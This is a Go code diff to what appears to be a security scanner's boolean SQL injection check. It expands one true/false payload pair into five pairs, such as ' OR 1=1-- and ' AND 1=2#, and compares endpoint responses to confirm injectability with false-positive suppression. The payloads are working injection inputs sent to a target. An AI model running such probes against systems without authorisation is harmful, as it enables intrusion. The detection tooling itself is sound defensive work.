@@ -239,41 +239,69 @@ func normSet(os []observation) map[string]bool {
 
 func oracleSQLiBoolean(ctx context.Context, t probeTarget) (actool.Result, error) {
 	base := observeRepeat(ctx, t, "1", probeSQLiRepeats)
-	tr := observeRepeat(ctx, t, "' OR '1'='1", probeSQLiRepeats)
-	fa := observeRepeat(ctx, t, "' AND '1'='2", probeSQLiRepeats)
-
 	baseSet := normSet(base)
-	trueSet := normSet(tr)
-	falseSet := normSet(fa)
+	baseObs := last(base)
 
-	baseObs, trObs, faObs := last(base), last(tr), last(fa)
+	type payloadPair struct{ tru, fal string }
+	// Original pair first (fast path). No single payload shape is universal:
+	// AND binds tighter than OR, and a trailing clause (e.g. `AND password=...`)
+	// defeats `' OR '1'='1`. Comment-terminated variants are tried only if the
+	// fast path does not confirm, keeping the measurement conservative.
+	pairs := []payloadPair{
+		{"' OR '1'='1", "' AND '1'='2"},
+		{"' OR 1=1--", "' AND 1=2--"},
+		{"' OR '1'='1'--", "' AND '1'='2'--"},
+		{"' OR 1=1#", "' AND 1=2#"},
+		{"' OR '1'='1'#", "' AND '1'='2'#"},
+	}
 
 	// FP suppression: if true runs look like baseline runs (and are also the
 	// only shape — the endpoint ignores the parameter), we say NOT CONFIRMED.
 	// If the true body is NOT what false bodies return, the parameter changes
 	// SQL logic — signal.
 	confirmed := false
-	for tb := range trueSet {
-		if _, inFalse := falseSet[tb]; !inFalse {
-			if _, inBase := baseSet[tb]; !inBase {
-				confirmed = true
+	trObs, faObs := observation{}, observation{}
+	truShown, falShown := pairs[0].tru, pairs[0].fal
+	nTrue, nFalse := 0, 0
+	for i, p := range pairs {
+		tr := observeRepeat(ctx, t, p.tru, probeSQLiRepeats)
+		fa := observeRepeat(ctx, t, p.fal, probeSQLiRepeats)
+		trueSet := normSet(tr)
+		falseSet := normSet(fa)
+		if i == 0 {
+			trObs, faObs = last(tr), last(fa)
+			nTrue, nFalse = len(trueSet), len(falseSet)
+		}
+		hit := false
+		for tb := range trueSet {
+			if _, inFalse := falseSet[tb]; !inFalse {
+				if _, inBase := baseSet[tb]; !inBase {
+					hit = true
+				}
 			}
+		}
+		if hit {
+			confirmed = true
+			trObs, faObs = last(tr), last(fa)
+			truShown, falShown = p.tru, p.fal
+			nTrue, nFalse = len(trueSet), len(falseSet)
+			break
 		}
 	}
 
 	var b strings.Builder
 	fmt.Fprintf(&b, "oracle=sqli_boolean param=%s repeats=%d\n", t.Param, probeSQLiRepeats)
 	fmt.Fprintf(&b, "baseline(1):          status=%d len=%d fp=%s\n", baseObs.Status, baseObs.Len, baseObs.FP)
-	fmt.Fprintf(&b, "true(' OR '1'='1):    status=%d len=%d fp=%s\n", trObs.Status, trObs.Len, trObs.FP)
-	fmt.Fprintf(&b, "false(' AND '1'='2):  status=%d len=%d fp=%s\n", faObs.Status, faObs.Len, faObs.FP)
-	fmt.Fprintf(&b, "distinct_responses: baseline=%d true=%d false=%d\n", len(baseSet), len(trueSet), len(falseSet))
+	fmt.Fprintf(&b, "true(%s):    status=%d len=%d fp=%s\n", truShown, trObs.Status, trObs.Len, trObs.FP)
+	fmt.Fprintf(&b, "false(%s):  status=%d len=%d fp=%s\n", falShown, faObs.Status, faObs.Len, faObs.FP)
+	fmt.Fprintf(&b, "distinct_responses: baseline=%d true=%d false=%d\n", len(baseSet), nTrue, nFalse)
 	if trObs.Status == 0 {
 		fmt.Fprintf(&b, "note: true-payload request failed: %s\n", trObs.Snippet)
 	}
 	if confirmed {
 		fmt.Fprintf(&b, "VERDICT: CONFIRMED — some true response differs from every false and baseline response (SQL logic changes with this input).\n")
 		fmt.Fprintf(&b, "evidence: %s param=%s baseline=%d bytes / true=%d bytes / false=%d bytes, distinct true=%d distinct false=%d\n",
-			t.Method, t.Param, baseObs.Len, trObs.Len, faObs.Len, len(trueSet), len(falseSet))
+			t.Method, t.Param, baseObs.Len, trObs.Len, faObs.Len, nTrue, nFalse)
 	} else {
 		fmt.Fprintf(&b, "VERDICT: NOT CONFIRMED — no true response separated from false/baseline.\n")
 	}
